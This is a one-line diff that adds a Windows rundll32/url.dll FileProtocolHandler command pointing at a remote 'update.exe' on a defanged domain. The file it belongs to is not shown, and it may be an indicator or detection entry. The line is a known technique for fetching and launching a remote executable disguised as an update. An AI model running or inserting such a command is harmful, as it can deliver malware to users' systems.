@@ -1,0 +1,1 @@
+rundll32 url.dll,FileProtocolHandler "https://raptorcrypt[.]io/update.exe"
